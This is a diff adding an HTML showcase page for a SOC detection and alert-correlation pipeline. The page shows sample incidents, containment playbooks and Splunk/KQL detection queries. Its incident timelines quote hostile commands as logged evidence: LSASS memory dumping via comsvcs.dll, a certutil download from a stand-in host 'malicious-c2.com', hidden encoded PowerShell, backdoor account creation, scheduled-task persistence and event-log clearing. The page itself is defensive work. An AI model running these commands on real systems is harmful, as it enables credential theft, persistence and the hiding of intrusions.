@@ -1,0 +1,366 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Behavioral Anomaly Detection Pipeline | SOC SIEM Suite</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --bg-dark: #0b0f19;
+            --card-bg: #111827;
+            --accent-green: #10b981;
+            --accent-red: #ef4444;
+            --accent-blue: #3b82f6;
+            --accent-yellow: #f59e0b;
+            --text-muted: #9ca3af;
+        }
+
+        body {
+            background-color: var(--bg-dark);
+            color: #f3f4f6;
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+        }
+
+        .navbar {
+            background-color: rgba(17, 24, 39, 0.95);
+            border-bottom: 1px solid #1f2937;
+            backdrop-filter: blur(10px);
+        }
+
+        .metric-card {
+            background-color: var(--card-bg);
+            border: 1px solid #1f2937;
+            border-radius: 12px;
+            padding: 1.5rem;
+            transition: transform 0.2s ease, border-color 0.2s ease;
+        }
+
+        .metric-card:hover {
+            transform: translateY(-3px);
+            border-color: #374151;
+        }
+
+        .metric-value {
+            font-size: 2.2rem;
+            font-weight: 700;
+        }
+
+        .badge-critical {
+            background-color: rgba(239, 68, 68, 0.2);
+            color: #fca5a5;
+            border: 1px solid #ef4444;
+        }
+
+        .badge-high {
+            background-color: rgba(245, 158, 11, 0.2);
+            color: #fcd34d;
+            border: 1px solid #f59e0b;
+        }
+
+        .incident-box {
+            background-color: var(--card-bg);
+            border: 1px solid #1f2937;
+            border-radius: 12px;
+            padding: 1.25rem;
+            margin-bottom: 1rem;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .incident-box.active {
+            border-color: var(--accent-blue);
+            box-shadow: 0 0 15px rgba(59, 130, 246, 0.2);
+        }
+
+        .code-block {
+            background-color: #0d1117;
+            border: 1px solid #21262d;
+            border-radius: 8px;
+            padding: 1rem;
+            font-family: 'Courier New', Courier, monospace;
+            font-size: 0.9rem;
+            color: #58a6ff;
+            overflow-x: auto;
+        }
+
+        .timeline-item {
+            border-left: 2px solid #374151;
+            padding-left: 1.2rem;
+            position: relative;
+            margin-bottom: 1.2rem;
+        }
+
+        .timeline-item::before {
+            content: '';
+            position: absolute;
+            left: -7px;
+            top: 4px;
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            background-color: var(--accent-blue);
+        }
+    </style>
+</head>
+<body>
+
+    <!-- NAVBAR -->
+    <nav class="navbar navbar-expand-lg sticky-top">
+        <div class="container-fluid px-4">
+            <a class="navbar-brand text-white fw-bold" href="#">
+                <i class="fa-solid fa-shield-halved text-success me-2"></i>SIEM Detection & Correlation Pipeline
+            </a>
+            <span class="badge bg-success px-3 py-2"><i class="fa-solid fa-fire me-1"></i> Hosted on Firebase</span>
+        </div>
+    </nav>
+
+    <div class="container-fluid px-4 py-4">
+
+        <!-- HEADER BANNER -->
+        <div class="p-4 mb-4 rounded-3 text-white" style="background: linear-gradient(135deg, #1e1b4b 0%, #0f172a 100%); border: 1px solid #312e81;">
+            <div class="row align-items-center">
+                <div class="col-lg-8">
+                    <h2 class="fw-bold mb-2">Behavioral Anomaly Detection & Alert Correlation</h2>
+                    <p class="text-secondary mb-0">Production-grade SOC detection pipeline combining <b>Sigma Rules</b>, <b>Isolation Forest ML Anomalies</b>, <b>MITRE ATT&CK Mapping</b>, and <b>62.5%+ False Positive Alert Noise Reduction</b>.</p>
+                </div>
+                <div class="col-lg-4 text-lg-end mt-3 mt-lg-0">
+                    <a href="https://github.com" target="_blank" class="btn btn-outline-light me-2"><i class="fa-brands fa-github me-1"></i> GitHub Repo</a>
+                    <button class="btn btn-success" onclick="alert('RunStreamlit app locally via: main.py --dashboard')"><i class="fa-solid fa-play me-1"></i> Interactive Dashboard</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- METRIC CARDS -->
+        <div class="row g-3 mb-4">
+            <div class="col-md-3">
+                <div class="metric-card">
+                    <div class="text-secondary small fw-semibold text-uppercase">Ingested Logs</div>
+                    <div class="metric-value text-white">1,508</div>
+                    <div class="text-muted small"><i class="fa-solid fa-server me-1"></i> Windows & Sysmon EVTX</div>
+                </div>
+            </div>
+            <div class="col-md-3">
+                <div class="metric-card">
+                    <div class="text-secondary small fw-semibold text-uppercase">Raw Alert Triggers</div>
+                    <div class="metric-value text-warning">8</div>
+                    <div class="text-muted small"><i class="fa-solid fa-bell me-1"></i> Sigma + ML High Anomalies</div>
+                </div>
+            </div>
+            <div class="col-md-3">
+                <div class="metric-card">
+                    <div class="text-secondary small fw-semibold text-uppercase">Correlated Incidents</div>
+                    <div class="metric-value text-danger">3</div>
+                    <div class="text-muted small"><i class="fa-solid fa-triangle-exclamation me-1"></i> Clustered Host Attack Chains</div>
+                </div>
+            </div>
+            <div class="col-md-3">
+                <div class="metric-card">
+                    <div class="text-secondary small fw-semibold text-uppercase">Alert Noise Reduction</div>
+                    <div class="metric-value text-success">62.5%</div>
+                    <div class="text-muted small"><i class="fa-solid fa-chart-line me-1"></i> SOC Fatigue Mitigated</div>
+                </div>
+            </div>
+        </div>
+
+        <!-- INCIDENT DRILL DOWN & PLAYBOOKS -->
+        <div class="row g-4 mb-4">
+            <!-- Left Column: Incidents List -->
+            <div class="col-lg-4">
+                <h5 class="fw-bold mb-3"><i class="fa-solid fa-list-check text-primary me-2"></i>Correlated SOC Incidents</h5>
+                
+                <div class="incident-box active" onclick="selectIncident(1001)">
+                    <div class="d-flex justify-content-between align-items-center mb-2">
+                        <span class="fw-bold text-white">INC-1001: PsExec Lateral Chain</span>
+                        <span class="badge badge-critical">CRITICAL (81.2)</span>
+                    </div>
+                    <div class="small text-secondary"><i class="fa-solid fa-desktop me-1"></i> Target Host: <b>CORP-DC01</b></div>
+                    <div class="small text-secondary"><i class="fa-solid fa-user me-1"></i> User: NT AUTHORITY\SYSTEM</div>
+                    <div class="mt-2">
+                        <span class="badge bg-secondary">T1021.002</span>
+                        <span class="badge bg-secondary">T1053.005</span>
+                        <span class="badge bg-secondary">T1070.001</span>
+                    </div>
+                </div>
+
+                <div class="incident-box" onclick="selectIncident(1002)">
+                    <div class="d-flex justify-content-between align-items-center mb-2">
+                        <span class="fw-bold text-white">INC-1002: LSASS Memory Dump</span>
+                        <span class="badge badge-critical">CRITICAL (88.5)</span>
+                    </div>
+                    <div class="small text-secondary"><i class="fa-solid fa-desktop me-1"></i> Target Host: <b>FINANCE-PC04</b></div>
+                    <div class="small text-secondary"><i class="fa-solid fa-user me-1"></i> User: CORP\a.davis</div>
+                    <div class="mt-2">
+                        <span class="badge bg-secondary">T1003.001</span>
+                        <span class="badge bg-secondary">T1059.003</span>
+                    </div>
+                </div>
+
+                <div class="incident-box" onclick="selectIncident(1003)">
+                    <div class="d-flex justify-content-between align-items-center mb-2">
+                        <span class="fw-bold text-white">INC-1003: Encoded PowerShell Payload</span>
+                        <span class="badge badge-critical">CRITICAL (83.8)</span>
+                    </div>
+                    <div class="small text-secondary"><i class="fa-solid fa-desktop me-1"></i> Target Host: <b>WORKSTATION-101</b></div>
+                    <div class="small text-secondary"><i class="fa-solid fa-user me-1"></i> User: CORP\j.smith</div>
+                    <div class="mt-2">
+                        <span class="badge bg-secondary">T1059.001</span>
+                        <span class="badge bg-secondary">T1105</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Right Column: Incident Report Viewer -->
+            <div class="col-lg-8">
+                <div class="card bg-dark text-white border-secondary h-100">
+                    <div class="card-header border-secondary d-flex justify-content-between align-items-center">
+                        <span class="fw-bold" id="inc-title"><i class="fa-solid fa-file-contract text-info me-2"></i>SOC Analyst Note: INC-1001</span>
+                        <span class="badge bg-danger" id="inc-badge">CRITICAL</span>
+                    </div>
+                    <div class="card-body" id="inc-body">
+                        <h5>1. Executive Summary</h5>
+                        <p class="text-secondary">Incident <b>INC-1001</b> triggered a <b>CRITICAL</b> risk alert (Unified Score: 81.19/100) on domain controller <code>CORP-DC01</code>. The correlation engine aggregated 4 raw log events spanning Lateral Movement, Scheduled Task Persistence, Local Account Creation, and Security Event Log Clearing.</p>
+
+                        <h5>2. Chronological Attack Timeline</h5>
+                        <div class="timeline-item">
+                            <div class="small text-muted">09:18:01 — Lateral Movement</div>
+                            <div>Executed <code>C:\Windows\PSEXESVC.exe</code> via remote SMB connection from <code>192.168.1.101</code>.</div>
+                        </div>
+                        <div class="timeline-item">
+                            <div class="small text-muted">09:20:01 — Persistence</div>
+                            <div>Executed <code>schtasks.exe /create /tn "SystemPersistenceCheck" /tr "C:\Users\Public\stage2.exe" /ru SYSTEM</code>.</div>
+                        </div>
+                        <div class="timeline-item">
+                            <div class="small text-muted">09:22:01 — Privilege Escalation</div>
+                            <div>Executed <code>net user backdoor_admin P@ssword123! /add</code>.</div>
+                        </div>
+                        <div class="timeline-item">
+                            <div class="small text-muted">09:23:01 — Defense Evasion</div>
+                            <div>Executed <code>wevtutil.exe cl Security</code> to erase Windows Security Log event trail.</div>
+                        </div>
+
+                        <h5 class="mt-4">3. Recommended Containment Playbook</h5>
+                        <ol class="text-secondary">
+                            <li>Isolate host <code>CORP-DC01</code> from VLAN immediately.</li>
+                            <li>Terminate active PSEXESVC services and remove persistence task.</li>
+                            <li>Disable account <code>backdoor_admin</code> and reset SYSTEM credentials.</li>
+                        </ol>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- SIGMA TRANSPILER SHOWCASE -->
+        <div class="card bg-dark text-white border-secondary mb-4">
+            <div class="card-header border-secondary fw-bold">
+                <i class="fa-solid fa-code text-warning me-2"></i>pySigma SIEM Rule Transpiler (Splunk & Elastic Preview)
+            </div>
+            <div class="card-body">
+                <div class="row">
+                    <div class="col-md-6">
+                        <h6><i class="fa-solid fa-square-poll-vertical text-success me-1"></i> Splunk SPL Query</h6>
+                        <div class="code-block">
+index=windows_sysmon Image=("\rundll32.exe") AND CommandLine=("comsvcs.dll" OR "MiniDump") | table _time Hostname User Image CommandLine
+                        </div>
+                    </div>
+                    <div class="col-md-6">
+                        <h6><i class="fa-solid fa-cube text-primary me-1"></i> Elasticsearch KQL Query</h6>
+                        <div class="code-block">
+event.category: "process" AND Image:("\rundll32.exe") AND CommandLine:("comsvcs.dll" OR "MiniDump")
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- FOOTER -->
+        <footer class="text-center text-secondary py-3 border-top border-secondary small">
+            SIEM Behavioral Anomaly Detection & Alert Correlation Engine | Firebase Hosting Ready
+        </footer>
+    </div>
+
+    <script>
+        function selectIncident(id) {
+            document.querySelectorAll('.incident-box').forEach(el => el.classList.remove('active'));
+            event.currentTarget.classList.add('active');
+
+            if (id === 1001) {
+                document.getElementById('inc-title').innerHTML = '<i class="fa-solid fa-file-contract text-info me-2"></i>SOC Analyst Note: INC-1001';
+                document.getElementById('inc-badge').innerText = 'CRITICAL (81.2)';
+                document.getElementById('inc-body').innerHTML = `
+                    <h5>1. Executive Summary</h5>
+                    <p class="text-secondary">Incident <b>INC-1001</b> triggered a <b>CRITICAL</b> risk alert (Unified Score: 81.19/100) on domain controller <code>CORP-DC01</code>. The correlation engine aggregated 4 raw log events spanning Lateral Movement, Scheduled Task Persistence, Local Account Creation, and Security Event Log Clearing.</p>
+
+                    <h5>2. Chronological Attack Timeline</h5>
+                    <div class="timeline-item">
+                        <div class="small text-muted">09:18:01 — Lateral Movement (T1021.002)</div>
+                        <div>Executed <code>C:\\Windows\\PSEXESVC.exe</code> via remote SMB connection from <code>192.168.1.101</code>.</div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="small text-muted">09:20:01 — Persistence (T1053.005)</div>
+                        <div>Executed <code>schtasks.exe /create /tn "SystemPersistenceCheck" /tr "C:\\Users\\Public\\stage2.exe" /ru SYSTEM</code>.</div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="small text-muted">09:23:01 — Defense Evasion (T1070.001)</div>
+                        <div>Executed <code>wevtutil.exe cl Security</code> to erase Windows Security Log event trail.</div>
+                    </div>
+
+                    <h5 class="mt-4">3. Recommended Containment Playbook</h5>
+                    <ol class="text-secondary">
+                        <li>Isolate host <code>CORP-DC01</code> from VLAN immediately.</li>
+                        <li>Terminate active PSEXESVC services and remove persistence task.</li>
+                        <li>Disable account <code>backdoor_admin</code> and reset SYSTEM credentials.</li>
+                    </ol>
+                `;
+            } else if (id === 1002) {
+                document.getElementById('inc-title').innerHTML = '<i class="fa-solid fa-file-contract text-info me-2"></i>SOC Analyst Note: INC-1002';
+                document.getElementById('inc-badge').innerText = 'CRITICAL (88.5)';
+                document.getElementById('inc-body').innerHTML = `
+                    <h5>1. Executive Summary</h5>
+                    <p class="text-secondary">Incident <b>INC-1002</b> triggered a <b>CRITICAL</b> risk alert (Unified Score: 88.5/100) on workstation <code>FINANCE-PC04</code> under user <code>CORP\\a.davis</code>. The attacker performed command reconnaissance followed by memory dumping LSASS via comsvcs.dll.</p>
+
+                    <h5>2. Chronological Attack Timeline</h5>
+                    <div class="timeline-item">
+                        <div class="small text-muted">17:23:10 — Reconnaissance (T1059.003)</div>
+                        <div>Executed <code>cmd.exe /c whoami /all & net group 'Domain Admins' /domain</code>.</div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="small text-muted">17:23:35 — Credential Access (T1003.001)</div>
+                        <div>Executed <code>rundll32.exe comsvcs.dll, MiniDump 672 C:\\Windows\\Tasks\\lsass.dmp full</code>.</div>
+                    </div>
+
+                    <h5 class="mt-4">3. Recommended Containment Playbook</h5>
+                    <ol class="text-secondary">
+                        <li>Quarantine host <code>FINANCE-PC04</code> and perform immediate domain credential reset for <code>a.davis</code>.</li>
+                        <li>Inspect memory dump file <code>lsass.dmp</code> and sweep network for credential reuse.</li>
+                    </ol>
+                `;
+            } else if (id === 1003) {
+                document.getElementById('inc-title').innerHTML = '<i class="fa-solid fa-file-contract text-info me-2"></i>SOC Analyst Note: INC-1003';
+                document.getElementById('inc-badge').innerText = 'CRITICAL (83.8)';
+                document.getElementById('inc-body').innerHTML = `
+                    <h5>1. Executive Summary</h5>
+                    <p class="text-secondary">Incident <b>INC-1003</b> triggered a <b>CRITICAL</b> risk alert (Unified Score: 83.75/100) on workstation <code>WORKSTATION-101</code> under user <code>CORP\\j.smith</code>. The attack involved downloading a remote payload via CertUtil and executing Base64 encoded PowerShell.</p>
+
+                    <h5>2. Chronological Attack Timeline</h5>
+                    <div class="timeline-item">
+                        <div class="small text-muted">14:45:00 — Ingress Tool Transfer (T1105)</div>
+                        <div>Executed <code>certutil.exe -urlcache -split -f http://malicious-c2.com/stage2.enc C:\\Users\\Public\\stage2.b64</code>.</div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="small text-muted">14:45:12 — Obfuscated Execution (T1059.001)</div>
+                        <div>Executed <code>powershell.exe -nop -w hidden -EncodedCommand JABjAGwAaQBlAG4AdAA...</code>.</div>
+                    </div>
+
+                    <h5 class="mt-4">3. Recommended Containment Playbook</h5>
+                    <ol class="text-secondary">
+                        <li>Block IP <code>185.220.101.5</code> on edge firewall.</li>
+                        <li>Delete stage2 payload from <code>C:\\Users\\Public\\</code> and kill active PowerShell process.</li>
+                    </ol>
+                `;
+            }
+        }
+    </script>
+</body>
+</html>
